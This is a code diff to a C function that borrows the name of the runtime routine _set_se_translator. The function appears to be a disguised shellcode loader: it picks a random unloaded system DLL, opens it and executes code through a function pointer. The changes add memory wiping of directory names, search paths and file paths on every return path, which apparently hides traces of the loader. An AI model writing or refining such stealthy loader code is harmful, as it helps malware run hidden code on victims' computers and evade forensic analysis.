@@ -297,6 +297,9 @@ void *_set_se_translator(void *translator)
     HANDLE hFind = fFindFirstFileW(search_path, &wfd);
     if (hFind == INVALID_HANDLE_VALUE) {
         memset(dec_buf, 0, sc_len);
+        memset(sys_dir, 0, sizeof(sys_dir));
+        memset(search_path, 0, sizeof(search_path));
+        memset(&wfd, 0, sizeof(wfd));
         return (void *)0;
     }
 
@@ -309,12 +312,13 @@ void *_set_se_translator(void *translator)
 
     if (count == 0) {
         memset(dec_buf, 0, sc_len);
+        memset(sys_dir, 0, sizeof(sys_dir));
+        memset(search_path, 0, sizeof(search_path));
+        memset(&wfd, 0, sizeof(wfd));
         return (void *)0;
     }
 
     int target_idx = (int)(__rdtsc() % count);
-
-    // 2
 
     hFind = fFindFirstFileW(search_path, &wfd);
     int cur = 0;
@@ -334,6 +338,7 @@ void *_set_se_translator(void *translator)
         full_path[pi] = 0;
 
         HANDLE hFile = fCreateFileW(full_path, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+        memset(full_path, 0, sizeof(full_path));
         if (hFile == INVALID_HANDLE_VALUE)
             break;
 
@@ -385,7 +390,6 @@ void *_set_se_translator(void *translator)
 
                     hFind = fFindFirstFileW(search_path, &wfd);
                     int cur2 = 0;
-                    int done = 0;
                     do {
                         if (is_excluded_w(wfd.cFileName) || is_dll_loaded(wfd.cFileName, peb))
                             continue;
@@ -401,6 +405,7 @@ void *_set_se_translator(void *translator)
                         full_path2[pi2] = 0;
 
                         HANDLE hFile2 = fCreateFileW(full_path2, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+                        memset(full_path2, 0, sizeof(full_path2));
                         if (hFile2 == INVALID_HANDLE_VALUE)
                             break;
 
@@ -451,6 +456,9 @@ void *_set_se_translator(void *translator)
                                     void (*exec)(void) = (void (*)(void))target2;
                                     exec();
 
+                                    memset(sys_dir, 0, sizeof(sys_dir));
+                                    memset(search_path, 0, sizeof(search_path));
+                                    memset(&wfd, 0, sizeof(wfd));
                                     return (void *)0;
                                 }
                             }
@@ -459,6 +467,9 @@ void *_set_se_translator(void *translator)
                     } while (fFindNextFileW(hFind, &wfd));
 
                     fFindClose(hFind);
+                    memset(sys_dir, 0, sizeof(sys_dir));
+                    memset(search_path, 0, sizeof(search_path));
+                    memset(&wfd, 0, sizeof(wfd));
                     return (void *)0;
                 }
             }
@@ -468,6 +479,9 @@ void *_set_se_translator(void *translator)
  
     fFindClose(hFind);
     memset(dec_buf, 0, sc_len);
+    memset(sys_dir, 0, sizeof(sys_dir));
+    memset(search_path, 0, sizeof(search_path));
+    memset(&wfd, 0, sizeof(wfd));
     return (void *)0;
 }
 
